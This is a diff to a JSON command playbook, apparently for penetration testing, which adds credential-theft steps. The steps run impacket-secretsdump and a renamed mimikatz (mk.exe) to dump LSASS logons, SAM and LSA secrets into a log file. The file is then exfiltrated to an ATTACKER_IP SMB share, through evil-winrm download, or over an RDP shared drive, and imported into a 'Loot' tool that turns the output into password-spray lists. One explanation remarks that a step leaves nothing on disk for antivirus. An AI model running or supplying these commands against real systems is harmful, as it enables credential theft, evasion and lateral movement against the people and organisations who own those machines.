@@ -18161,8 +18161,8 @@
     "section": "PROOF"
    },
    {
-    "cmd": "impacket-secretsdump '<USER>':'<PASS>'@$IP",
-    "explanation": "SAM and LSA secrets in one remote pass - nothing on disk for AV",
+    "cmd": "impacket-secretsdump '<USER>':'<PASS>'@$IP -outputfile dump",
+    "explanation": "SAM and LSA secrets in one remote pass - nothing on disk for AV · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
     "section": "DUMP",
     "route": "Creds only (from Kali)",
     "env": "kali"
@@ -18214,8 +18214,29 @@
     "route": "A shell on the box"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell",
+    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
+    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot",
+    "section": "DUMP",
+    "route": "A shell on the box"
+   },
+   {
+    "cmd": "download C:/Windows/Temp/mk.txt",
+    "explanation": "evil-winrm built-in: pulls mk.txt to the folder you launched evil-winrm from",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "ps"
+   },
+   {
+    "cmd": "net use \\\\ATTACKER_IP\\s /user:k k & copy C:\\Windows\\Temp\\mk.txt \\\\ATTACKER_IP\\s\\ ",
+    "explanation": "No evil-winrm? Start impacket-smbserver s . -smb2support -username k -password k on Kali first, then copy mk.txt back over it",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
     "section": "DUMP",
     "route": "A shell on the box"
    },
@@ -18263,8 +18284,8 @@
     "fallback": true
    },
    {
-    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords",
+    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
+    "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
     "section": "DUMP",
     "route": "A shell on the box",
     "fallback": true,
@@ -18305,8 +18326,21 @@
     "route": "RDP session on the box"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session",
+    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
+    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "copy C:\\Windows\\Temp\\mk.txt \\\\tsclient\\evil\\ ",
+    "explanation": "RDP: mk.txt lands in ~/evil on Kali through the shared drive",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
@@ -18326,8 +18360,8 @@
     "fallback": true
    },
    {
-    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "explanation": "Kali, in ~/evil: parse the hives",
+    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
+    "explanation": "Kali, in ~/evil: parse the hives · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
     "section": "DUMP",
     "route": "RDP session on the box",
     "fallback": true,
@@ -19856,8 +19890,8 @@
     "section": "PROOF"
    },
    {
-    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "explanation": "SAM, LSA secrets and the cached domain logons in one remote pass - nothing on disk for AV. _SC_ entries are service-account passwords in cleartext",
+    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP -outputfile dump",
+    "explanation": "SAM, LSA secrets and the cached domain logons in one remote pass - nothing on disk for AV. _SC_ entries are service-account passwords in cleartext · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
     "section": "DUMP",
     "route": "Creds only (from Kali)",
     "env": "kali"
@@ -19909,8 +19943,29 @@
     "route": "A shell on the box"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell",
+    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
+    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot",
+    "section": "DUMP",
+    "route": "A shell on the box"
+   },
+   {
+    "cmd": "download C:/Windows/Temp/mk.txt",
+    "explanation": "evil-winrm built-in: pulls mk.txt to the folder you launched evil-winrm from",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "ps"
+   },
+   {
+    "cmd": "net use \\\\ATTACKER_IP\\s /user:k k & copy C:\\Windows\\Temp\\mk.txt \\\\ATTACKER_IP\\s\\ ",
+    "explanation": "No evil-winrm? Start impacket-smbserver s . -smb2support -username k -password k on Kali first, then copy mk.txt back over it",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
     "section": "DUMP",
     "route": "A shell on the box"
    },
@@ -19958,8 +20013,8 @@
     "fallback": true
    },
    {
-    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords",
+    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
+    "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
     "section": "DUMP",
     "route": "A shell on the box",
     "fallback": true,
@@ -20000,8 +20055,21 @@
     "route": "RDP session on the box"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session",
+    "cmd": "C:\\Windows\\Temp\\mk.exe \"log C:\\Windows\\Temp\\mk.txt\" \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
+    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "copy C:\\Windows\\Temp\\mk.txt \\\\tsclient\\evil\\ ",
+    "explanation": "RDP: mk.txt lands in ~/evil on Kali through the shared drive",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
@@ -20021,8 +20089,8 @@
     "fallback": true
    },
    {
-    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "explanation": "Kali, in ~/evil: parse the hives",
+    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
+    "explanation": "Kali, in ~/evil: parse the hives · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
     "section": "DUMP",
     "route": "RDP session on the box",
     "fallback": true,
